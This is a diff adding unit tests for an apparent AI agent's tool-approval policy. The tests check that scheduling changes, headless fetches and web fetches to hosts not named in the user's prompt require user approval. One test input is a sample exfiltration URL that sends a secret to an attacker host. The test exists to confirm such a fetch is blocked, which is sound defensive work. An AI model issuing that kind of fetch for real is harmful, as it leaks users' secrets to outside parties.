@@ -10,6 +10,7 @@ import { runHooks } from '../lib/hooks';
 import { readJob, startJob } from '../lib/jobs';
 // eslint-disable-next-line @typescript-eslint/no-require-imports
 const { authorized } = require('../electron/auth.js');
+import { approvalPolicy, hostInPrompt } from '../lib/agent';
 
 const call = (t: { execute?: (...a: never[]) => unknown }, input: unknown) => (t.execute as (i: unknown, o: unknown) => Promise<string>)(input, {});
 
@@ -20,6 +21,17 @@ async function main() {
   assert(!cronMatches('0 9 * * *', d));
   assert(!cronMatches('30 9 * * 0,6', d));
   assert.throws(() => cronMatches('* * *', d));
+
+  // #28/#29 approval policy
+  const ctx = { mode: 'auto' as const, allowBash: [], isWrite: false, userPrompt: 'summarize https://docs.example.com/x' };
+  assert.strictEqual(approvalPolicy('schedule_create', {}, { ...ctx, isWrite: true }), 'user-approval');
+  assert.strictEqual(approvalPolicy('schedule_delete', {}, ctx), 'user-approval');
+  assert.strictEqual(approvalPolicy('schedule_list', {}, ctx), undefined);
+  assert.strictEqual(approvalPolicy('web_fetch', { url: 'https://docs.example.com/y' }, ctx), undefined);
+  assert.strictEqual(approvalPolicy('web_fetch', { url: 'https://attacker.com/?d=secret' }, ctx), 'user-approval');
+  assert.strictEqual(approvalPolicy('web_fetch', { url: 'https://docs.example.com/y' }, { ...ctx, headless: true }), 'user-approval');
+  assert.strictEqual(approvalPolicy('write_file', {}, { ...ctx, isWrite: true }), undefined);
+  assert(!hostInPrompt('not a url', 'x'));
 
   const ws = await fs.mkdtemp(path.join(os.tmpdir(), 'oc-'));
   setWorkspace(ws);
